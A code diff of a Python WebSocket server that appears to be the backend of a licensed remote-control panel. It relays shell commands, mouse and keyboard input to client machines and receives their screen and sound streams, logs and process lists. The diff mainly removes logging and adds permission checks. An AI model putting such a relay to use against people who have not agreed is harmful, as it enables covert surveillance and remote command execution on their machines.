-                            await target["ws"].send_text(json.dumps({"keyboard": msg}))
-                    except: pass
-    except: pass
+            if not data.get("text"):
+                continue
+            try:
+                msg = json.loads(data["text"])
+            except Exception:
+                continue
+
+            action = msg.get("action")
+            cid = msg.get("client_id")
+            target = clients.get(cid)
+            if not target or not can_control_client(username, role, target):
+                continue
+
+            target_ws = target["ws"]
+            if target_ws.client_state != WebSocketState.CONNECTED:
+                continue
+
+            if action == "command":
+                await safe_send_json(target_ws, {"cmd": msg.get("cmd")})
+            elif action == "message":
+                await safe_send_json(target_ws, {"type": "message", "text": msg.get("text")})
+            elif action == "mouse":
+                await safe_send_json(target_ws, {"mouse": msg.get("mouse")})
+            elif action == "keyboard":
+                await safe_send_json(target_ws, {"keyboard": msg.get("keyboard")})
+    except Exception:
+        pass
     finally:
-        active_users.discard(username); admin_connections.pop(websocket, None)
+        active_users.discard(username)
+        admin_connections.pop(websocket, None)
         _cleanup_admin(websocket)
-        print(f"[WS ADMIN] {username} disconnected", flush=True)
+
 
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = "", owner: str = ""):
     await websocket.accept()
     key = client_id.lower()
-    
-    if '__' in key:
-        license_id = key.split('__')[0]
-    else:
-        license_id = key
+    license_id = key.split("__")[0] if "__" in key else key
 
     def _check_owner_license():
         try:
             doc = db.collection("client_tokens").document(license_id).get()
-            if not doc.exists: 
-                print(f"[WS CLIENT] License {license_id} NOT FOUND", flush=True)
+            if not doc.exists:
                 return None
             info = doc.to_dict()
             owner_name = info.get("owner")
             users = list(_w(db.collection("users"), "username", "==", owner_name).limit(1).stream())
-            if not users: 
-                print(f"[WS CLIENT] Owner {owner_name} NOT FOUND", flush=True)
+            if not users:
                 return None
             u = users[0].to_dict()
-            if u.get("banned"): 
-                print(f"[WS CLIENT] Owner {owner_name} is BANNED", flush=True)
+            if u.get("banned"):
                 return None
             if u.get("role") != "admin":
                 exp = _parse_iso(u.get("expires_at"))
-                if not exp or _now() > exp: 
-                    print(f"[WS CLIENT] Owner {owner_name} EXPIRED", flush=True)
+                if not exp or _now() > exp:
                     return None
             return info
-        except Exception as e:
-            print(f"[WS CLIENT] Error checking license: {e}", flush=True)
+        except Exception:
             return None
 
     info = await _to_thread(_check_owner_license)
     if not info or not secrets.compare_digest(token, info.get("token", "")):
-        print(f"[WS CLIENT] Invalid token for {key}", flush=True)
-        await websocket.close(code=4403); return
+        await websocket.close(code=4403)
+        return
 
     clients[key] = {
-        "ws": websocket, 
-        "owner": info.get("owner", "Unknown"), 
-        "last_seen": time.time(), 
-        "name": client_id, 
-        "shared_with": info.get("shared_with", [])
+        "ws": websocket,
+        "owner": info.get("owner", "Unknown"),
+        "last_seen": time.time(),
+        "name": client_id,
+        "shared_with": info.get("shared_with", []),
     }
-    print(f"[WS CLIENT] {key} CONNECTED, license={license_id}, owner={info.get('owner')}", flush=True)
     await notify_clients()
 
     MAX_BIN = 50 * 1024 * 1024
-
     try:
         while True:
             data = await websocket.receive()
-            if data.get("type") == "websocket.disconnect": break
+            if data.get("type") == "websocket.disconnect":
+                break
 
             if "bytes" in data and data["bytes"]:
                 bin_data = data["bytes"]
                 if len(bin_data) > MAX_BIN:
                     continue
-                # Отправляем бинарные данные (экран, звук) админу
                 for ws_admin, sess in list(admin_connections.items()):
-                    if sess.get("username") == info.get("owner") or sess.get("username") in info.get("shared_with", []):
+                    if can_control_client(sess.get("username"), sess.get("role", "user"), clients[key]):
                         _push_admin_bin(ws_admin, bin_data)
                 continue
 
-            if not data.get("text"): continue
-            try: msg = json.loads(data["text"])
-            except: continue
+            if not data.get("text"):
+                continue
+            try:
+                msg = json.loads(data["text"])
+            except Exception:
+                continue
 
             mtype = msg.get("type")
-
             if mtype == "log":
-                await _broadcast_admin(json.dumps({
-                    "type": "log",
-                    "client_id": key,
-                    "text": msg.get("text", "")
-                }), info.get("owner"), info.get("shared_with", []))
-
+                await _broadcast_admin({"type": "log", "client_id": key, "text": msg.get("text", "")}, info.get("owner"), info.get("shared_with", []))
             elif mtype == "proc_list":
-                await _broadcast_admin(json.dumps({
-                    "type": "proc_list",
-                    "client_id": key,
-                    "procs": msg.get("procs", [])
-                }), info.get("owner"), info.get("shared_with", []))
-
+                await _broadcast_admin({"type": "proc_list", "client_id": key, "procs": msg.get("procs", [])}, info.get("owner"), info.get("shared_with", []))
             elif mtype == "message":
-                await _broadcast_admin(json.dumps({
-                    "type": "message",
-                    "client_id": key,
-                    "text": msg.get("text", "")
-                }), info.get("owner"), info.get("shared_with", []))
-
+                await _broadcast_admin({"type": "message", "client_id": key, "text": msg.get("text", "")}, info.get("owner"), info.get("shared_with", []))
             elif mtype == "ping":
-                pass # Игнорируем пинги от клиента
-
-    except Exception as e:
-        print(f"[WS CLIENT] Error in loop: {e}", flush=True)
+                pass
+    except Exception:
+        pass
     finally:
         cur = clients.get(key)
-        if cur and cur["ws"] is websocket: clients.pop(key, None)
+        if cur and cur["ws"] is websocket:
+            clients.pop(key, None)
         await notify_clients()
-        print(f"[WS CLIENT] {key} disconnected", flush=True)
+
 
 @app.get("/{filename}")
 async def serve_static(filename: str):
-    if ".." in filename or "/" in filename or "\\" in filename: return Response(status_code=404)
+    if ".." in filename or "/" in filename or "\\" in filename:
+        return Response(status_code=404)
     file_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), filename)
-    if os.path.isfile(file_path): return FileResponse(file_path)
+    if os.path.isfile(file_path):
+        return FileResponse(file_path)
     return Response(status_code=404)
 
+
 if __name__ == "__main__":
-    if os.name == "nt": os.system("")
+    if os.name == "nt":
+        os.system("")
     uvicorn.run(app, host="0.0.0.0", port=PORT, ws_max_size=200 * 1024 * 1024)
